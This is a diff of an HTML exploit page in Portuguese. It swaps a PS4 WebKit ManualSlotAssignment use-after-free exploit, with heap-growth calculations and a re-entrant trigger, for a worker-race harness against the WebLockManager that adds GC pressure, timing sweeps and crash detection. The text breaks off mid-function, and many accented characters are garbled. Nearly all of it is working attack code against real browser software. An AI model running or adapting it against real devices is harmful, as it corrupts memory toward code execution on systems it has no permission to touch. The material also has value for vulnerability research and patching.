@@ -1,341 +1,654 @@
 <!DOCTYPE html>
-<html>
+<html lang="pt-BR">
 <head>
 <meta charset="utf-8">
-<title>ManualSlotAssignment UAF — PS4 v3 (fix shouldFireSlotchangeEvent)</title>
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<title>WebLockManager UAF � Diagn�stico PS4</title>
 <style>
-body { background:#111; color:#ccc; font-family:monospace; font-size:13px; padding:16px; }
-#log { white-space:pre; line-height:1.7; }
-.ok   { color:#4f4; }
-.err  { color:#f44; }
-.warn { color:#fa0; }
-.info { color:#48f; }
-.head { color:#fff; font-weight:bold; }
+:root {
+  --bg: #0d0f12; --panel: #161920; --border: #252a35;
+  --txt: #c8cdd8; --dim: #5a6070; --green: #3ddc84;
+  --red: #ff4f5a; --yellow: #f5c842; --blue: #4fa3ff;
+  --mono: 'Courier New', monospace;
+}
+* { box-sizing: border-box; margin: 0; padding: 0; }
+body { background: var(--bg); color: var(--txt); font: 13px/1.5 var(--mono);
+       padding: 12px; min-height: 100vh; }
+h1 { font-size: 14px; color: var(--blue); margin-bottom: 10px; letter-spacing: 1px; }
+#prereq { font-size: 12px; margin-bottom: 10px; padding: 6px 10px;
+          border-left: 3px solid var(--border); }
+.ok  { color: var(--green); }
+.err { color: var(--red); }
+.warn { color: var(--yellow); }
+
+/* Estrat�gias */
+.strategies { display: grid; grid-template-columns: 1fr 1fr; gap: 8px; margin-bottom: 10px; }
+@media (max-width: 600px) { .strategies { grid-template-columns: 1fr; } }
+.card { background: var(--panel); border: 1px solid var(--border);
+        border-radius: 4px; padding: 10px; }
+.card h2 { font-size: 11px; color: var(--yellow); margin-bottom: 6px; letter-spacing: 0.5px; }
+.card p  { font-size: 11px; color: var(--dim); margin-bottom: 8px; line-height: 1.4; }
+.row { display: flex; align-items: center; gap: 6px; flex-wrap: wrap; margin-bottom: 6px; }
+label { font-size: 11px; color: var(--dim); }
+input[type=number], select {
+  background: var(--bg); border: 1px solid var(--border); color: var(--txt);
+  font: 12px var(--mono); padding: 2px 5px; width: 60px; border-radius: 2px; }
+select { width: auto; }
+button {
+  background: #1e2535; border: 1px solid #3a4255; color: var(--blue);
+  font: 11px var(--mono); padding: 3px 10px; cursor: pointer; border-radius: 2px; }
+button:hover { background: #2a3450; }
+button:disabled { opacity: 0.4; cursor: default; }
+button.stop { color: var(--red); border-color: #552030; }
+.status { font-size: 11px; min-height: 16px; margin-top: 6px; }
+
+/* Log */
+#logbox { background: var(--panel); border: 1px solid var(--border); border-radius: 4px;
+          padding: 8px; height: 200px; overflow-y: auto; font-size: 11px; }
+#logbox .ts  { color: var(--dim); }
+#logbox .inf { color: var(--txt); }
+#logbox .ok  { color: var(--green); }
+#logbox .err { color: var(--red); }
+#logbox .warn{ color: var(--yellow); }
+.log-controls { display: flex; gap: 6px; margin-bottom: 6px; align-items: center; }
+#crash-banner { display:none; background:#3d1010; border:1px solid var(--red);
+                border-radius:4px; padding:8px 12px; margin-bottom:10px; color:var(--red); font-size:12px; }
 </style>
 </head>
-<body><div id="log"></div>
+<body>
+<h1>? WebLockManager UAF � Multi-Abordagem (PS4 / AppleWebKit 605.1.15)</h1>
+
+<div id="crash-banner"></div>
+<div id="prereq">Verificando pr�-requisitos�</div>
+
+<div class="strategies">
+
+  <!-- S1: Signal-first + busywait sweep -->
+  <div class="card">
+    <h2>S1 � Signal-first + Busywait</h2>
+    <p>Worker sinaliza ANTES das queries. Main thread faz busy-wait para permitir que o worker thread complete o cleanup do <code>ScriptExecutionContext</code> antes dos lambdas serem processados.</p>
+    <div class="row">
+      <label>Delay</label>
+      <select id="s1-delay">
+        <option value="1">1ms</option><option value="2">2ms</option>
+        <option value="5">5ms</option><option value="10" selected>10ms</option>
+        <option value="20">20ms</option><option value="50">50ms</option>
+        <option value="100">100ms</option><option value="200">200ms</option>
+      </select>
+      <label>Queries/worker</label>
+      <input type="number" id="s1-q" value="1000" min="100" max="5000">
+    </div>
+    <div class="row">
+      <label>Itera��es</label>
+      <input type="number" id="s1-n" value="300" min="10">
+      <button id="s1-run" onclick="runS1()">Run</button>
+      <button id="s1-stop" class="stop" onclick="stopS1()" disabled>Stop</button>
+    </div>
+    <div id="s1-status" class="status"></div>
+  </div>
+
+  <!-- S2: Sweep autom�tico de delays -->
+  <div class="card">
+    <h2>S2 � Delay Sweep Autom�tico</h2>
+    <p>Roda S1 com delays crescentes (1 ? 200ms). Identifica o limiar onde o worker context � removido do mapa global antes dos lambdas chegarem. Resultado esperado: queda de <code>ensureOnContextThread</code> ? crash/UAF.</p>
+    <div class="row">
+      <label>Iter/delay</label>
+      <input type="number" id="s2-n" value="50" min="10">
+      <label>Queries</label>
+      <input type="number" id="s2-q" value="800" min="100">
+    </div>
+    <div class="row">
+      <button id="s2-run" onclick="runS2()">Run Sweep</button>
+      <button id="s2-stop" class="stop" onclick="stopS2()" disabled>Stop</button>
+    </div>
+    <div id="s2-status" class="status"></div>
+  </div>
+
+  <!-- S3: Concurrent workers -->
+  <div class="card">
+    <h2>S3 � Flood Concorrente</h2>
+    <p>N workers simult�neos, todos com padr�o signal-first. A probabilidade de pelo menos um worker ter seu context removido entre o postMessage dos lambdas e o processamento cresce linearmente com N.</p>
+    <div class="row">
+      <label>Workers</label>
+      <input type="number" id="s3-w" value="20" min="2" max="50">
+      <label>Queries</label>
+      <input type="number" id="s3-q" value="500" min="100">
+    </div>
+    <div class="row">
+      <label>Batches</label>
+      <input type="number" id="s3-n" value="100" min="10">
+      <label>Delay</label>
+      <select id="s3-delay">
+        <option value="5">5ms</option><option value="10" selected>10ms</option>
+        <option value="20">20ms</option>
+      </select>
+    </div>
+    <div class="row">
+      <button id="s3-run" onclick="runS3()">Run</button>
+      <button id="s3-stop" class="stop" onclick="stopS3()" disabled>Stop</button>
+    </div>
+    <div id="s3-status" class="status"></div>
+  </div>
+
+  <!-- S4: abortLockRequest path -->
+  <div class="card">
+    <h2>S4 � abortLockRequest Path</h2>
+    <p>Testa o <code>CompletionHandler</code> de <code>abortLockRequest()</code>. Worker faz <code>request()</code> com <code>AbortSignal</code>, sinaliza, aborta todos os requests, fecha. C�digo diferente de <code>query()</code> mas mesmo padr�o de destrui��o cross-thread.</p>
+    <div class="row">
+      <label>Requests/worker</label>
+      <input type="number" id="s4-r" value="200" min="10" max="1000">
+      <label>Delay</label>
+      <select id="s4-delay">
+        <option value="5">5ms</option><option value="10" selected>10ms</option>
+        <option value="20">20ms</option><option value="50">50ms</option>
+      </select>
+    </div>
+    <div class="row">
+      <label>Itera��es</label>
+      <input type="number" id="s4-n" value="300" min="10">
+      <button id="s4-run" onclick="runS4()">Run</button>
+      <button id="s4-stop" class="stop" onclick="stopS4()" disabled>Stop</button>
+    </div>
+    <div id="s4-status" class="status"></div>
+  </div>
+
+  <!-- S5: Sa�da natural sem close() expl�cito -->
+  <div class="card">
+    <h2>S5 � Natural Exit (sem close/terminate)</h2>
+    <p>Worker executa queries e termina naturalmente (fim do script). Sem <code>self.close()</code> ou <code>terminate()</code> externo. O WebKit agenda a destrui��o do <code>WorkerThread</code> em path diferente � pode remover o context do mapa em timing distinto.</p>
+    <div class="row">
+      <label>Queries</label>
+      <input type="number" id="s5-q" value="1000" min="100">
+      <label>Delay p�s-ready</label>
+      <select id="s5-delay">
+        <option value="10">10ms</option><option value="20" selected>20ms</option>
+        <option value="50">50ms</option><option value="100">100ms</option>
+      </select>
+    </div>
+    <div class="row">
+      <label>Itera��es</label>
+      <input type="number" id="s5-n" value="300" min="10">
+      <button id="s5-run" onclick="runS5()">Run</button>
+      <button id="s5-stop" class="stop" onclick="stopS5()" disabled>Stop</button>
+    </div>
+    <div id="s5-status" class="status"></div>
+  </div>
+
+  <!-- S6: Lock contention (snapshot mais lento) -->
+  <div class="card">
+    <h2>S6 � Lock Contention (snapshot lento)</h2>
+    <p>Main thread segura N locks ativos antes das queries. O <code>WebLockRegistry::shared().snapshot()</code> precisa enumerar todos os locks ativos � mais trabalho por lambda ? mais tempo para o worker context ser removido entre lambdas.</p>
+    <div class="row">
+      <label>Locks ativos</label>
+      <input type="number" id="s6-l" value="100" min="10" max="500">
+      <label>Queries</label>
+      <input type="number" id="s6-q" value="1000" min="100">
+    </div>
+    <div class="row">
+      <label>Itera��es</label>
+      <input type="number" id="s6-n" value="200" min="10">
+      <label>Delay</label>
+      <select id="s6-delay">
+        <option value="10" selected>10ms</option><option value="20">20ms</option>
+      </select>
+    </div>
+    <div class="row">
+      <button id="s6-run" onclick="runS6()">Run</button>
+      <button id="s6-stop" class="stop" onclick="stopS6()" disabled>Stop</button>
+    </div>
+    <div id="s6-status" class="status"></div>
+  </div>
+
+</div>
+
+<div class="log-controls">
+  <span style="font-size:11px;color:var(--dim)">LOG</span>
+  <button onclick="clearLog()">Limpar</button>
+  <span id="crash-counter" style="font-size:11px;color:var(--dim)"></span>
+</div>
+<div id="logbox"></div>
+
 <script>
-'use strict';
+// --- DETEC��O DE CRASH (reload = crash no PS4) -------------------------------
+const STORE_KEY  = 'wl_uaf_state';
+const prevState  = (() => { try { return JSON.parse(localStorage.getItem(STORE_KEY) || 'null'); } catch { return null; } })();
+let   totalReloads = prevState ? prevState.reloads : 0;
+let   lastStrategy = prevState ? prevState.strategy : null;
+let   lastIter     = prevState ? prevState.iter     : 0;
 
-/* ═══════════════════════════════════════════════════════════════════════
-   TRÊS CAUSAS RAIZ IDENTIFICADAS NA ANÁLISE DO ARQUIVO DO PS4
-   ═══════════════════════════════════════════════════════════════════════
-
-   CAUSA 1 — shouldFireSlotchangeEvent() = false  [BLOQUEADOR PRINCIPAL]
-   -----------------------------------------------------------------------
-   addSlotElementByName() (PS4 linha ~467):
-       if (!shadowRoot.shouldFireSlotchangeEvent())
-           return;                        ← retorna CEDO sem chamar...
-       if (assignedNodesForSlot(...))     ← ...m_slots.ensure() ← contador++
-   
-   Consequência: sem listeners de slotchange, ghost slots NUNCA entram em
-   m_slots. WeakHashMap só tem 2 entradas (targetSlot, otherSlot). Cleanup
-   não encontra WeakPtrs nulos → sem rehash → sem UAF.
-   
-   Dupla consequência: slotManualAssignmentDidChange() (PS4 linha ~528):
-       if (!shadowRoot.shouldFireSlotchangeEvent())
-           return;    ← retorna antes de scheduleSlotChangeEventIfNeeded()
-   
-   effectiveCurrent (ponteiro bruto) é obtido mas NUNCA dereferenciado.
-   O UAF não dispara independente do GC.
-
-   FIX → Adicionar listeners ANTES do loop de ghosts:
-       targetSlot.addEventListener('slotchange', () => {});
-       otherSlot.addEventListener('slotchange', () => {});
-
-   CAUSA 2 — GC não roda de forma confiável
-   -----------------------------------------------------------------------
-   Sem GCController.collect(), o JSC não garante que WeakPtrs sejam
-   nulados antes do trigger. FIX → Pressão de memória + múltiplos yields.
-
-   CAUSA 3 — Pump counts fora do alvo (versão do WTF::WeakHashMap)
-   -----------------------------------------------------------------------
-   Com listeners ativos: setupOps = ghosts + 4
-   WTF::HashTable cresce quando (size+1)*4 >= cap*3 (75% load), início cap=8
-
-   ghost | setupOps | cap | threshold(2x) | target | threshold(4x) | target
-   ------+----------+-----+---------------+--------+---------------+-------
-      20 |       24 |  64 |           128 |    102 |           256 |    230
-      30 |       34 |  64 |           128 |     92 |           256 |    220
-      40 |       44 |  64 |           128 |     82 |           256 |    210
-      50 |       54 | 128 |           256 |    200 |           512 |    456
-      60 |       64 | 128 |           256 |    190 |           512 |    446
-      70 |       74 | 128 |           256 |    180 |           512 |    436
-      80 |       84 | 128 |           256 |    170 |           512 |    426
-      90 |       94 | 128 |           256 |    160 |           512 |    416
-     100 |      104 | 256 |           512 |    406 |          1024 |    918
-
-   Original usava pumps ∈ [ghosts, 3*ghosts] → cobria ghosts=40 (82 ✓),
-   mas ERRAVA ghosts=20 (102 não coberto), ghosts=30 (92 não coberto), etc.
-   FIX → Calcular targets precisos + range ±12 ao redor de cada target.
-   ═══════════════════════════════════════════════════════════════════════ */
-
-const L = document.getElementById('log');
-function log(msg, cls) {
-    const s = document.createElement('span');
-    if (cls) s.className = cls;
-    s.textContent = msg + '\n';
-    L.appendChild(s);
+function saveState(strategy, iter) {
+  try { localStorage.setItem(STORE_KEY, JSON.stringify({ reloads: totalReloads, strategy, iter, ts: Date.now() })); } catch {}
+}
+function clearState() {
+  try { localStorage.removeItem(STORE_KEY); } catch {}
 }
 
-/* ── Cálculo preciso dos pump targets ───────────────────────────────── */
-function wtfCapAfterN(n) {
-    // WTF::HashTable: initial cap=8, doubles quando (i+1)*4 >= cap*3
-    let cap = 8;
-    for (let i = 0; i < n; i++)
-        if ((i + 1) * 4 >= cap * 3) cap *= 2;
-    return cap;
+if (prevState && (Date.now() - prevState.ts) < 30000) {
+  // Reload dentro de 30s = prov�vel crash
+  totalReloads++;
+  const banner = document.getElementById('crash-banner');
+  banner.style.display = 'block';
+  banner.textContent = `? RELOAD DETECTADO � prov�vel crash (reload #${totalReloads}, estrat�gia: ${lastStrategy}, itera��o: ${lastIter})`;
+  log(`CRASH/RELOAD detectado � estrat�gia ${lastStrategy} iter ${lastIter}`, 'err');
+  saveState(lastStrategy, lastIter);
 }
+document.getElementById('crash-counter').textContent =
+  `Reloads detectados: ${totalReloads}`;
 
-function computePumpTargets(ghosts) {
-    // Com listeners ativos:
-    // targetSlot add, otherSlot add, targetSlot.assign, otherSlot.assign,
-    // + N ghost adds = ghosts+4 chamadas a m_slots.ensure durante o setup
-    const setupOps = ghosts + 4;
-    const cap = wtfCapAfterN(setupOps);
-    const targets = new Set();
-    for (const mult of [2, 4]) {           // 2× cap ou 4× cap (varia por versão do WTF)
-        const threshold = mult * cap;
-        const base = threshold - setupOps - 2;  // pumps exatos para UAF
-        for (let d = -12; d <= 12; d++)
-            if (base + d > 0) targets.add(base + d);
+// --- HELPERS -----------------------------------------------------------------
+
+// GC por press�o de mem�ria (infraestrutura PS4)
+function forceGC(pressure = 80) {
+    function gcRec(n) {
+          if (n < 1)
+              return {};
+          var temp = {i: "ab" + i + (i / 100000)};
+          temp += "foo";
+          gcRec(n-1);
     }
-    return [...targets].sort((a, b) => a - b);
+    for (var i = 0; i < 10000; i++)
+    gcRec(10);
 }
 
-/* ── GC sem GCController ─────────────────────────────────────────────
-   JSC precisa de um full GC (não apenas Eden GC) para nular WeakPtrs.
-   Estratégia: múltiplas rodadas de pressão com yields assíncronos para
-   dar tempo ao GC incremental do JSC completar entre os frames.          */
-async function forceGC() {
-    if (window.GCController)                     { GCController.collect(); return 'GCController'; }
-    if (typeof gc === 'function')                { gc();                   return 'gc()'; }
-    if (window.internals?.garbageCollect)        { internals.garbageCollect(); return 'internals'; }
+function busywait(ms) {
+  const end = Date.now() + ms;
+  while (Date.now() < end) { /* spin */ }
+}
 
-    // Rodada 1: objetos JS (pressão no heap de JSC)
-    for (let round = 0; round < 6; round++) {
-        let heap = new Array(80000).fill(null).map((_, i) => ({ i, v: new Uint8Array(32) }));
-        heap = null;
-        await new Promise(r => setTimeout(r, 80));
+function mkWorkerURL(src) {
+  return URL.createObjectURL(new Blob([src], { type: 'application/javascript' }));
+}
+
+let logEl = document.getElementById('logbox');
+function log(msg, cls = 'inf') {
+  const ts = new Date().toLocaleTimeString('pt-BR', { hour12: false });
+  const d = document.createElement('div');
+  d.innerHTML = `<span class="ts">${ts}</span> <span class="${cls}">${msg}</span>`;
+  logEl.appendChild(d);
+  logEl.scrollTop = logEl.scrollHeight;
+}
+function clearLog() { logEl.innerHTML = ''; }
+
+function setStatus(id, msg, cls = 'inf') {
+  const el = document.getElementById(id + '-status');
+  if (el) { el.className = `status ${cls}`; el.textContent = msg; }
+}
+
+function lockBtn(id, running) {
+  document.getElementById(id + '-run').disabled = running;
+  document.getElementById(id + '-stop').disabled = !running;
+}
+
+// --- PR�-REQUISITO -----------------------------------------------------------
+const preEl = document.getElementById('prereq');
+if (typeof navigator.locks === 'undefined') {
+  preEl.innerHTML = '<span class="err">? Web Locks API ausente � sem suporte no PS4 desta vers�o</span>';
+} else {
+  preEl.innerHTML = '<span class="ok">? navigator.locks dispon�vel</span> &nbsp;|&nbsp; testando Worker�';
+  const diagSrc = mkWorkerURL(`self.postMessage('ok');`);
+  const dw = new Worker(diagSrc);
+  dw.onmessage = () => {
+    preEl.innerHTML = '<span class="ok">? navigator.locks dispon�vel</span> &nbsp;|&nbsp; <span class="ok">? Workers OK</span>';
+    // Verificar locks.query no worker
+    const qs = mkWorkerURL(`
+      if (typeof self.navigator.locks === 'undefined') { self.postMessage('no-locks'); }
+      else self.navigator.locks.query().then(() => self.postMessage('query-ok')).catch(() => self.postMessage('query-err'));
+    `);
+    const qw = new Worker(qs);
+    qw.onmessage = e => {
+      const cls = e.data === 'query-ok' ? 'ok' : 'err';
+      preEl.innerHTML += ` &nbsp;|&nbsp; <span class="${cls}">Worker locks.query(): ${e.data}</span>`;
+      log(`Pr�-requisitos: locks.query() no Worker = ${e.data}`, cls === 'ok' ? 'ok' : 'err');
+    };
+  };
+  dw.onerror = () => {
+    preEl.innerHTML += ' &nbsp;|&nbsp; <span class="err">? Workers falhou</span>';
+    log('Worker creation falhou', 'err');
+  };
+}
+
+// --- S1: SIGNAL-FIRST + BUSYWAIT ---------------------------------------------
+let s1Stop = false;
+function stopS1() { s1Stop = true; }
+
+function runS1() {
+  s1Stop = false;
+  lockBtn('s1', true);
+  const delay  = parseInt(document.getElementById('s1-delay').value);
+  const nQ     = parseInt(document.getElementById('s1-q').value);
+  const maxN   = parseInt(document.getElementById('s1-n').value);
+  log(`S1 start: delay=${delay}ms, queries=${nQ}, iter=${maxN}`, 'warn');
+
+  // Worker sinaliza ANTES das queries � assim a main thread est� em busy-wait
+  // enquanto os lambdas callOnMainThread s�o postados E o close() � executado.
+  // Ap�s o busy-wait, os lambdas s�o processados quando o context deve estar removido.
+  const src = mkWorkerURL(`
+    self.onmessage = function() {
+      self.postMessage('ready');
+      for (var i = 0; i < ${nQ}; i++) self.navigator.locks.query();
+      self.close();
+    };
+  `);
+
+  let iter = 0;
+  function next() {
+    if (s1Stop || iter >= maxN) {
+      log(`S1 fim: ${iter} itera��es (delay=${delay}ms)`, iter >= maxN ? 'ok' : 'warn');
+      setStatus('s1', iter >= maxN ? `? ${iter}/${maxN} OK` : `Parado em ${iter}`, iter >= maxN ? 'ok' : 'warn');
+      lockBtn('s1', false);
+      clearState();
+      return;
     }
+    iter++;
+    setStatus('s1', `iter ${iter}/${maxN}`, 'inf');
+    saveState('S1', iter);
 
-    // Rodada 2: ArrayBuffers (pressão no heap C++ rastreado pelo GC)
-    // Conservador para não crashar por OOM no PS4 (heap limitada)
-    for (let round = 0; round < 3; round++) {
-        let bufs = [];
-        try { for (let i = 0; i < 60; i++) bufs.push(new ArrayBuffer(512 * 1024)); }
-        catch(e) {}
-        bufs = null;
-        await new Promise(r => setTimeout(r, 150));
+    const w = new Worker(src);
+    w.onerror = e => { log(`S1 worker err: ${e.message}`, 'err'); setTimeout(next, 0); };
+    w.onmessage = () => {
+      // ? Ponto cr�tico: main thread trava aqui enquanto worker thread faz cleanup
+      busywait(delay);
+      // Ap�s o busywait: callOnMainThread lambdas do worker ser�o processados.
+      // Se o ScriptExecutionContext foi removido do mapa durante o busywait:
+      //   ? ensureOnContextThread() retorna false
+      //   ? CompletionHandler (com DeferredPromise) destru�do na main thread
+      //   ? UAF (crash/corrup��o silenciosa)
+      forceGC(60);
+      setTimeout(next, 0);
+    };
+    w.postMessage('go');
+  }
+  next();
+}
+
+// --- S2: DELAY SWEEP AUTOM�TICO ----------------------------------------------
+let s2Stop = false;
+function stopS2() { s2Stop = true; }
+
+function runS2() {
+  s2Stop = false;
+  lockBtn('s2', true);
+  const perDelay = parseInt(document.getElementById('s2-n').value);
+  const nQ       = parseInt(document.getElementById('s2-q').value);
+  const delays   = [1, 2, 5, 10, 20, 50, 100, 200];
+  log(`S2 sweep: delays=${delays.join(',')}ms, ${perDelay} iter/delay, queries=${nQ}`, 'warn');
+
+  const src = mkWorkerURL(`
+    self.onmessage = function() {
+      self.postMessage('ready');
+      for (var i = 0; i < ${nQ}; i++) self.navigator.locks.query();
+      self.close();
+    };
+  `);
+
+  let di = 0, iter = 0;
+  function next() {
+    if (s2Stop) {
+      log('S2 parado', 'warn');
+      lockBtn('s2', false);
+      clearState();
+      return;
     }
-
-    // Rodada 3: micro-tasks criam checkpoints de GC no JSC
-    for (let i = 0; i < 20; i++)
-        await Promise.resolve();
-
-    // Espera final para o sweep completar
-    await new Promise(r => setTimeout(r, 600));
-    return 'memory-pressure';
-}
-
-/* ── Detecção de GC via WeakRef (se disponível) ─────────────────────── */
-function makeGCCanary() {
-    try {
-        if (typeof WeakRef === 'undefined') return null;
-        let obj = { alive: true };
-        const ref = new WeakRef(obj);
-        obj = null;
-        return ref;
-    } catch(e) { return null; }
-}
-
-function gcDidRun(canary) {
-    if (!canary) return null; // indeterminado
-    return canary.deref() === undefined;
-}
-
-/* ── Setup ───────────────────────────────────────────────────────────
-   FIX PRINCIPAL: listeners adicionados ANTES do loop de ghosts.
-   Isso garante shouldFireSlotchangeEvent() = true durante as inserções,
-   fazendo addSlotElementByName() chamar assignedNodesForSlot() →
-   m_slots.ensure() → ghost slots entram em m_slots como entradas WeakPtr.
-   Após GC, essas entradas ficam com WeakPtr nulos → cleanup as remove →
-   tabela encolhe → rehash libera o bucket array → UAF.                   */
-function setup(ghosts, pumps) {
-    const host = document.body.appendChild(document.createElement('div'));
-    const sr   = host.attachShadow({ mode: 'open', slotAssignment: 'manual' });
-
-    const targetSlot = sr.appendChild(document.createElement('slot'));
-    const otherSlot  = sr.appendChild(document.createElement('slot'));
-
-    /* ★ FIX CAUSA 1: adicionar listeners AGORA, antes dos ghosts ★ */
-    targetSlot.addEventListener('slotchange', () => {});
-    otherSlot.addEventListener('slotchange',  () => {});
-
-    const childA = host.appendChild(document.createElement('span'));
-    const childB = host.appendChild(document.createElement('span'));
-    targetSlot.assign(childA);
-    otherSlot.assign(childB);
-
-    // Ghost slots: com listeners ativos, addSlotElementByName() chama
-    // assignedNodesForSlot() → m_slots.ensure(ghost) → ghost entra em m_slots.
-    // Após .remove(), nenhuma referência forte sobra → elegível para GC.
-    // GC nula o WeakPtr no m_slots → cleanup remove + tabela encolhe → rehash.
-    for (let i = 0; i < ghosts; i++)
-        sr.appendChild(document.createElement('slot')).remove();
-
-    return { host, targetSlot, pumps };
-}
-
-/* ── Trigger ─────────────────────────────────────────────────────────
-   Mesmo trigger do original. O path re-entrante é:
-   targetSlot.assign(newNode)
-     → slotManualAssignmentDidChange(targetSlot, [childA], [newNode], sr)
-       → effectiveCurrent = assignedNodesForSlot(targetSlot, sr)  ← PONTEIRO BRUTO
-         → m_slots.ensure(targetSlot) → counter = setupOps + pumps + 1
-                                         (ainda < threshold → sem cleanup)
-       → RenderTreeUpdater::tearDownRenderersAfterSlotChange(host)
-           → ComposedTreeIterator visita otherSlot
-             → otherSlot.assignedNodes() → assignedNodesForSlot(otherSlot, sr)
-               → m_slots.ensure(otherSlot) → counter = setupOps + pumps + 2
-                                              (>= threshold → CLEANUP!)
-               → removeNullWeakPtrs() remove N ghosts nulos
-               → tabela encolhe → rehash libera bucket array antigo
-               → effectiveCurrent aponta para memória liberada ← UAF
-       → scheduleSlotChangeEventIfNeeded()
-           → effectiveCurrent->size() / effectiveCurrent->at(i) ← DEREF UAF
-   Crash esperado aqui se a memória foi liberada.                          */
-function trigger({ host, targetSlot, pumps }) {
-    // Avança o contador até threshold - setupOps - 2
-    for (let i = 0; i < pumps; i++)
-        targetSlot.assignedNodes();
-
-    // Dispara o assign que causa a re-entrada e o UAF
-    targetSlot.assign(host.appendChild(document.createElement('span')));
-    host.remove();
-}
-
-/* ── Orquestrador principal ─────────────────────────────────────────── */
-async function run() {
-    log('═══════════════════════════════════════════════════', 'head');
-    log(' ManualSlotAssignment UAF — PS4 Browser (v3)       ', 'head');
-    log('═══════════════════════════════════════════════════', 'head');
-    log('');
-
-    // ── Diagnóstico de APIs ──────────────────────────────────────────
-    log('[0] Checando APIs...', 'info');
-    let supported = true;
-    try {
-        const h = document.createElement('div');
-        const sr = h.attachShadow({ mode: 'open', slotAssignment: 'manual' });
-        const s  = sr.appendChild(document.createElement('slot'));
-        if (typeof s.assign !== 'function') throw new Error('slot.assign ausente');
-        log('  ✓ slotAssignment:manual + slot.assign() OK', 'ok');
-    } catch(e) {
-        log('  ✗ ERRO: ' + e.message, 'err');
-        log('  → Código C++ vulnerável existe mas não acessível via JS nesta build.', 'warn');
-        supported = false;
+    if (di >= delays.length) {
+      log('S2 sweep completo � sem crash observado', 'ok');
+      setStatus('s2', '? Sweep completo', 'ok');
+      lockBtn('s2', false);
+      clearState();
+      return;
     }
-    if (!supported) return;
+    const delay = delays[di];
+    if (iter >= perDelay) { di++; iter = 0; next(); return; }
+    iter++;
+    setStatus('s2', `delay=${delay}ms iter ${iter}/${perDelay}`, 'inf');
+    saveState('S2', `delay=${delay}ms_iter=${iter}`);
 
-    const gcApi = window.GCController ? 'GCController' :
-                  typeof gc === 'function' ? 'gc()' :
-                  window.internals ? 'internals' : 'memory-pressure';
-    log('  GC disponível: ' + gcApi, gcApi === 'memory-pressure' ? 'warn' : 'ok');
+    const w = new Worker(src);
+    w.onerror = () => setTimeout(next, 0);
+    w.onmessage = () => {
+      busywait(delay);
+      forceGC(60);
+      setTimeout(next, 0);
+    };
+    w.postMessage('go');
+  }
+  next();
+}
 
-    // ── Canário de GC ───────────────────────────────────────────────
-    log('');
-    log('[1] Configurando canário de GC...', 'info');
-    const canary = makeGCCanary();
-    log('  WeakRef ' + (canary ? '✓ disponível (detecção precisa)' : '✗ indisponível (sem detecção)'),
-        canary ? 'ok' : 'warn');
+// --- S3: CONCURRENT WORKERS --------------------------------------------------
+let s3Stop = false;
+function stopS3() { s3Stop = true; }
 
-    // ── Fase 1: Setup de todos os casos ─────────────────────────────
-    log('');
-    log('[2] Construindo casos de teste com pump targets precisos...', 'info');
-    const cases = [];
-    for (const ghosts of [20, 30, 40, 50, 60, 70, 80, 90, 100]) {
-        const targets = computePumpTargets(ghosts);
-        for (const pumps of targets)
-            cases.push(setup(ghosts, pumps));
+function runS3() {
+  s3Stop = false;
+  lockBtn('s3', true);
+  const nW    = parseInt(document.getElementById('s3-w').value);
+  const nQ    = parseInt(document.getElementById('s3-q').value);
+  const maxN  = parseInt(document.getElementById('s3-n').value);
+  const delay = parseInt(document.getElementById('s3-delay').value);
+  log(`S3 start: ${nW} workers concorrentes, queries=${nQ}, batches=${maxN}, delay=${delay}ms`, 'warn');
+
+  const src = mkWorkerURL(`
+    self.onmessage = function() {
+      self.postMessage('ready');
+      for (var i = 0; i < ${nQ}; i++) self.navigator.locks.query();
+      self.close();
+    };
+  `);
+
+  let batch = 0;
+  function nextBatch() {
+    if (s3Stop || batch >= maxN) {
+      log(`S3 fim: ${batch} batches de ${nW} workers`, batch >= maxN ? 'ok' : 'warn');
+      setStatus('s3', batch >= maxN ? `? ${batch}/${maxN}` : `Parado em ${batch}`, batch >= maxN ? 'ok' : 'warn');
+      lockBtn('s3', false);
+      clearState();
+      return;
     }
-    log(`  ${cases.length} casos criados (targets 2×cap e 4×cap ± 12)`, 'ok');
+    batch++;
+    setStatus('s3', `batch ${batch}/${maxN} (${nW}�workers)`, 'inf');
+    saveState('S3', batch);
 
-    // Exibe targets calculados
-    log('');
-    log('  Targets por ghost count:', 'info');
-    for (const ghosts of [20, 30, 40, 50, 60, 70, 80, 90, 100]) {
-        const setupOps = ghosts + 4;
-        const cap = wtfCapAfterN(setupOps);
-        const t2 = 2*cap - setupOps - 2;
-        const t4 = 4*cap - setupOps - 2;
-        log(`  ghosts=${ghosts.toString().padStart(3)} cap=${cap.toString().padStart(4)}  target(2x)=${t2.toString().padStart(4)}  target(4x)=${t4.toString().padStart(4)}`);
-    }
-
-    // ── Fase 2: GC ──────────────────────────────────────────────────
-    log('');
-    log('[3] Forçando GC (nula WeakPtrs nos ghost slots)...', 'info');
-    log('  Rodada 1: pressão em heap JS...', 'warn');
-    const gcMethod = await forceGC();
-    log(`  Método: ${gcMethod}`, 'warn');
-
-    if (canary) {
-        const ran = gcDidRun(canary);
-        if (ran) {
-            log('  ✓ CONFIRMADO: GC rodou (canário coletado)', 'ok');
-        } else {
-            log('  ✗ GC pode não ter rodado. Tentando mais pressão...', 'err');
-            await forceGC();
-            await new Promise(r => setTimeout(r, 1000));
-            const ran2 = gcDidRun(canary);
-            log('  ' + (ran2 ? '✓ GC rodou na segunda tentativa' : '✗ GC ainda não confirmado'), ran2 ? 'ok' : 'err');
+    let done = 0, firstReady = false;
+    for (let i = 0; i < nW; i++) {
+      const w = new Worker(src);
+      w.onerror = () => { if (++done === nW) { forceGC(60); setTimeout(nextBatch, 0); } };
+      w.onmessage = () => {
+        // Apenas o PRIMEIRO 'ready' dispara o busywait para maximizar o overlap
+        if (!firstReady) {
+          firstReady = true;
+          busywait(delay);
         }
-    } else {
-        log('  (não foi possível confirmar GC sem WeakRef)', 'warn');
-        // Segunda rodada de GC por precaução
-        log('  Rodada 2 de pressão...', 'warn');
-        await forceGC();
+        if (++done === nW) { forceGC(60); setTimeout(nextBatch, 0); }
+      };
+      w.postMessage('go');
     }
+  }
+  nextBatch();
+}
+// --- S4: ABORT LOCK REQUEST PATH ---------------------------------------------
+let s4Stop = false;
+function stopS4() { s4Stop = true; }
 
-    // ── Fase 3: Layout ───────────────────────────────────────────────
-    log('');
-    log('[4] Forçando layout (cria renderers para tearDownRenderersAfterSlotChange)...', 'info');
-    void document.body.offsetHeight;
-    await new Promise(r => setTimeout(r, 60));
-    log(`  offsetHeight = ${document.body.offsetHeight}`, 'ok');
+function runS4() {
+  s4Stop = false;
+  lockBtn('s4', true);
